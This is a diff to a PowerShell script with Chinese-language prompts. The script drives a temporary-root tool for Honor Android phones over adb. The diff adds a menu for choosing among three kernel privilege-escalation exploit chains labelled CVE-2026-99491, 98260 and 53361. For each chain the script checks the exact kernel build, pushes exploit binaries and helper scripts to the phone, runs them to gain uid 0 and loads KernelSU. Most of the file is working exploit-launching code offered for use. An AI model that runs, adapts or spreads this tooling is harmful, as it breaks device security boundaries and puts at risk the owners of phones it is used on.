@@ -1,7 +1,9 @@
 ﻿param(
     [string]$Serial = "",
     [ValidateSet("kernelsu", "ksunext", "sukisu", "nova")]
-    [string]$Manager = "kernelsu"
+    [string]$Manager = "kernelsu",
+    [ValidateSet("99491", "98260", "53361")]
+    [string]$Chain = "99491"
 )
 
 $ErrorActionPreference = "Stop"
@@ -9,12 +11,40 @@ $HERE = Split-Path -Parent $MyInvocation.MyCommand.Path
 $PAYLOAD = Join-Path $HERE "payload"
 $WORK = "/data/local/tmp/cve99491"
 $REL = "6.12.58-android16-6-g142ddad31e60-abogki576095858-4k"
-$SYMS = "ko-syms-$REL.txt"
+$KERNELS_98260 = @(
+    $REL,
+    "6.12.58-android16-6-g3a7ac1674240-abogki541502914-4k",
+    "6.12.38-android16-5-gfde7767f6ef6-abogki481467632-4k"
+)
 
 function Fail([string]$message) {
     Write-Host ""
     Write-Host "错误: $message" -ForegroundColor Red
     exit 1
+}
+
+if ($PSBoundParameters.Count -eq 0) {
+    Write-Host ""
+    Write-Host "荣耀临时 root 工具 · USB 调试电脑版"
+    Write-Host "=============================================="
+    Write-Host "  1. CVE-2026-99491  主链 · 已验证 · g142"
+    Write-Host "  2. CVE-2026-98260  实验备用 · g142 / g3a7ac / gfde"
+    Write-Host "  3. CVE-2026-53361  实验备用 · g142"
+    Write-Host ""
+    $choice = Read-Host "请选择漏洞链 [1/2/3，默认 1]"
+    if ($null -eq $choice) { $choice = "" } else { $choice = $choice.Trim() }
+    switch ($choice) {
+        "1" { $Chain = "99491" }
+        "2" { $Chain = "98260" }
+        "3" { $Chain = "53361" }
+        ""  { $Chain = "99491" }
+        "99491" { $Chain = "99491" }
+        "98260" { $Chain = "98260" }
+        "53361" { $Chain = "53361" }
+        default { Fail "无效选择: $choice" }
+    }
+    Write-Host "已选择 CVE-2026-$Chain；管理器使用 KernelSU 官方（可用 -Manager 切换）。"
+    Write-Host ""
 }
 
 switch ($Manager) {
@@ -25,6 +55,27 @@ switch ($Manager) {
     default    { Fail "不支持的管理器: $Manager" }
 }
 
+if ($Chain -ne "99491" -and $Manager -ne "kernelsu") {
+    Fail "CVE-2026-$Chain 备用链仅支持 KernelSU 官方管理器（kernelsu）。"
+}
+
+switch ($Chain) {
+    "99491" {
+        $chainDir = $PAYLOAD
+        $baseFiles = @("exp", "ksud", "kernelsu.ko", "profile.json", "extract_manager.sh")
+    }
+    "98260" {
+        $chainDir = Join-Path $PAYLOAD "cve98260"
+        $baseFiles = @("run.sh", "root_stage.sh", "magicroot", "libmagicroot.so", "clean.sh")
+    }
+    "53361" {
+        $chainDir = Join-Path $PAYLOAD "cve53361"
+        $baseFiles = @("cve53361", "ksu_chain.sh", "cve53361-post.sh", "hb-manager.ko",
+            "ko_patch", "ksud-cleanroom", "syms_kernel.txt", "run_53361.sh")
+    }
+    default { Fail "不支持的漏洞链: $Chain" }
+}
+
 $adbCmdInfo = Get-Command adb -ErrorAction SilentlyContinue
 if (-not $adbCmdInfo) {
     Fail "找不到 adb。请安装 Android platform-tools，并把 adb 加入 PATH。"
@@ -32,9 +83,8 @@ if (-not $adbCmdInfo) {
 $adbCmd = $adbCmdInfo.Source
 if (-not $adbCmd) { $adbCmd = "adb" }
 
-$required = @("exp", "ksud", "kernelsu.ko", "profile.json", "extract_manager.sh", $SYMS)
-foreach ($f in $required) {
-    if (-not (Test-Path (Join-Path $PAYLOAD $f))) {
+foreach ($f in $baseFiles) {
+    if (-not (Test-Path (Join-Path $chainDir $f))) {
         Fail "payload 缺少 $f。请完整解压本文件夹。"
     }
 }
@@ -84,8 +134,29 @@ $kernel = Get-ShellLine "uname -r"
 Write-Host "ADB 设备: $Serial"
 Write-Host "设备型号: $model"
 Write-Host "内核版本: $kernel"
-if ($kernel -ne $REL) {
-    Fail "当前内核不是本脚本支持的 g142 版本: $REL"
+Write-Host "漏洞链: CVE-2026-$Chain"
+
+if ($Chain -eq "99491" -or $Chain -eq "53361") {
+    if ($kernel -ne $REL) {
+        Fail "CVE-2026-$Chain 仅支持 g142 内核: $REL"
+    }
+} else {
+    if ($KERNELS_98260 -notcontains $kernel) {
+        Fail "CVE-2026-98260 仅支持以下内核:`n$($KERNELS_98260 -join "`n")"
+    }
+}
+
+$syms = ""
+if ($Chain -eq "99491") {
+    $syms = "ko-syms-$REL.txt"
+    if (-not (Test-Path (Join-Path $chainDir $syms))) {
+        Fail "payload 缺少 g142 符号表: $syms"
+    }
+} elseif ($Chain -eq "98260") {
+    $syms = "ko-syms-$kernel.txt"
+    if (-not (Test-Path (Join-Path $chainDir $syms))) {
+        Fail "payload 缺少当前内核符号表: $syms"
+    }
 }
 
 $mods = Get-ShellLine "grep '^kernelsu ' /proc/modules 2>/dev/null"
@@ -106,9 +177,21 @@ $parked = Get-ShellLine "cat $WORK/PARKED 2>/dev/null"
 if ($bootId -and ($bootId -eq $parked)) {
     Fail "当前开机周期存在 PARKED 标记。必须完整重启手机并等待至少 5 分钟后再试。"
 }
+if ($Chain -eq "98260") {
+    $parked2 = Get-ShellLine "cat /data/local/tmp/cve98260/PARKED 2>/dev/null"
+    if ($bootId -and ($bootId -eq $parked2)) {
+        Fail "98260 在当前开机周期留下了 PARKED 标记。必须完整重启手机后再试。"
+    }
+}
 $ran = Get-ShellLine "cat $WORK/exp.bootid 2>/dev/null"
 if ($bootId -and ($bootId -eq $ran)) {
-    Fail "本次开机已经运行过一次 99491。请重启手机并等待至少 5 分钟后再试。"
+    Fail "本次开机已经运行过一次提权。请重启手机并等待至少 5 分钟后再试。"
+}
+
+if ($Chain -ne "99491") {
+    $PKG = "me.weishu.kernelsu"
+    $LABEL = "KernelSU"
+    $FLAVOR = "kernelsu"
 }
 
 $pkgPath = Get-ShellLine "pm path $PKG 2>/dev/null"
@@ -135,41 +218,69 @@ if ([int]::TryParse($upText, [ref]$up)) {
     Write-Host "[!] 未读取到开机时间，继续执行。"
 }
 
-Write-Host "部署 payload 到 $WORK ..."
-$remove = "mkdir -p $WORK; rm -rf $WORK/cache; rm -f $WORK/exp $WORK/kernelsu.ko $WORK/ksud $WORK/profile.json $WORK/extract_manager.sh $WORK/$SYMS $WORK/ksu-patched.ko $WORK/ksu-patched2.ko"
-$removeOut = Get-ShellOutput $remove
-if ($removeOut -match "Permission denied") {
-    Fail "部署前清理旧文件失败: $removeOut"
-}
+$pushFiles = @($baseFiles)
+if ($Chain -ne "53361") { $pushFiles += $syms }
 
-foreach ($f in $required) {
-    Write-Host "  push $f"
-    $local = Join-Path $PAYLOAD $f
-    & $adbCmd -s $Serial push $local "$WORK/$f" | Out-Null
-    if ($LASTEXITCODE -ne 0) {
-        Fail "adb push 失败: $f"
+Write-Host ""
+Write-Host "部署 CVE-2026-$Chain payload ..."
+
+if ($Chain -eq "99491") {
+    $remove = "mkdir -p $WORK; rm -rf $WORK/cache; rm -f $WORK/exp $WORK/kernelsu.ko $WORK/ksud $WORK/profile.json $WORK/extract_manager.sh $WORK/$syms $WORK/ksu-patched.ko $WORK/ksu-patched2.ko"
+    $removeOut = Get-ShellOutput $remove
+    if ($removeOut -match "Permission denied") {
+        Fail "部署前清理旧文件失败: $removeOut"
     }
-}
-Get-ShellOutput "chmod 755 $WORK/exp $WORK/ksud" | Out-Null
+    foreach ($f in $pushFiles) {
+        Write-Host "  push $f"
+        & $adbCmd -s $Serial push (Join-Path $chainDir $f) "$WORK/$f" | Out-Null
+        if ($LASTEXITCODE -ne 0) { Fail "adb push 失败: $f" }
+    }
+    Get-ShellOutput "chmod 755 $WORK/exp $WORK/ksud" | Out-Null
 
-if ($Manager -eq "kernelsu") {
-    $ksud = "$WORK/ksud"
-    $ko = "$WORK/kernelsu.ko"
-    Write-Host "使用内置 KernelSU 官方 ksud/LKM。"
+    if ($Manager -eq "kernelsu") {
+        $ksud = "$WORK/ksud"
+        $ko = "$WORK/kernelsu.ko"
+        Write-Host "使用内置 KernelSU 官方 ksud/LKM。"
+    } else {
+        Write-Host "从管理器安装包中提取 ksud/LKM..."
+        $ex = Get-ShellOutput "sh $WORK/extract_manager.sh $PKG $WORK 2>&1"
+        Write-Host $ex
+        if ($ex -notmatch "MGR_OK") {
+            Fail "管理器载荷提取失败。请确认管理器已安装，或改用 -Manager kernelsu。"
+        }
+        $ksud = "$WORK/cache/ksud"
+        $ko = "$WORK/cache/kernelsu.ko"
+    }
+    $cmd = "cd $WORK && CVE99491_KSUD=$ksud CVE99491_KO=$ko CVE99491_KSU_MANAGER=$PKG CVE99491_FLAVOR=$FLAVOR ./exp --mode=real_cred --ksu --profile ./profile.json --workdir $WORK --pm-backend=pm --syms ./$syms 2>&1"
+} elseif ($Chain -eq "98260") {
+    $target = "/data/local/tmp/cve98260"
+    $removeOut = Get-ShellOutput "mkdir -p $target; rm -rf $target/cache; rm -f $target/*"
+    foreach ($f in $pushFiles) {
+        Write-Host "  push $f"
+        & $adbCmd -s $Serial push (Join-Path $chainDir $f) "$target/$f" | Out-Null
+        if ($LASTEXITCODE -ne 0) { Fail "adb push 失败: $f" }
+    }
+    Get-ShellOutput "chmod 755 $target/magicroot $target/libmagicroot.so $target/run.sh $target/root_stage.sh" | Out-Null
+    $markOut = Get-ShellOutput "mkdir -p $WORK && printf '%s\n' '$bootId' > $WORK/exp.bootid 2>&1"
+    if ($markOut -match "Permission denied") { Fail "写入本次开机标记失败: $markOut" }
+    $cmd = "cd $target && sh run.sh 2>&1"
 } else {
-    Write-Host "从管理器安装包中提取 ksud/LKM..."
-    $ex = Get-ShellOutput "sh $WORK/extract_manager.sh $PKG $WORK 2>&1"
-    Write-Host $ex
-    if ($ex -notmatch "MGR_OK") {
-        Fail "管理器载荷提取失败。请确认管理器已安装，或改用 -Manager kernelsu。"
+    $target = "/data/local/tmp/pc53361"
+    $removeOut = Get-ShellOutput "mkdir -p $target; rm -f $target/*"
+    foreach ($f in $pushFiles) {
+        Write-Host "  push $f"
+        & $adbCmd -s $Serial push (Join-Path $chainDir $f) "$target/$f" | Out-Null
+        if ($LASTEXITCODE -ne 0) { Fail "adb push 失败: $f" }
     }
-    $ksud = "$WORK/cache/ksud"
-    $ko = "$WORK/cache/kernelsu.ko"
+    Get-ShellOutput "chmod 755 $target/cve53361 $target/ksu_chain.sh $target/cve53361-post.sh $target/ksud-cleanroom $target/ko_patch $target/run_53361.sh" | Out-Null
+    $markOut = Get-ShellOutput "mkdir -p $WORK && printf '%s\n' '$bootId' > $WORK/exp.bootid 2>&1"
+    if ($markOut -match "Permission denied") { Fail "写入本次开机标记失败: $markOut" }
+    $cmd = "CVE53361_SRC=$target CVE53361_MANAGER_PKG=me.weishu.kernelsu sh $target/run_53361.sh 2>&1"
 }
 
-Write-Host "开始执行 99491 提权，通常需要 1-3 分钟。"
+Write-Host ""
+Write-Host "开始执行 CVE-2026-$Chain 提权，通常需要 1-3 分钟。"
 Write-Host "请保持手机亮屏，不要触摸屏幕、不要切换应用。"
-$cmd = "cd $WORK && CVE99491_KSUD=$ksud CVE99491_KO=$ko CVE99491_KSU_MANAGER=$PKG CVE99491_FLAVOR=$FLAVOR ./exp --mode=real_cred --ksu --profile ./profile.json --workdir $WORK --pm-backend=pm --syms ./$SYMS 2>&1"
 & $adbCmd -s $Serial shell $cmd 2>&1 | ForEach-Object { Write-Host $_ }
 
 Write-Host ""
@@ -179,6 +290,7 @@ $su = Get-ShellOutput "su -c id 2>&1"
 Write-Host $su
 if ($su -match "uid=0") {
     Write-Host "临时 ROOT 成功（仅本次开机有效，重启后失效）。" -ForegroundColor Green
+    Write-Host "漏洞链: CVE-2026-$Chain"
     Write-Host "请打开 KernelSU 管理器，确认状态显示“工作中”。"
     exit 0
 }
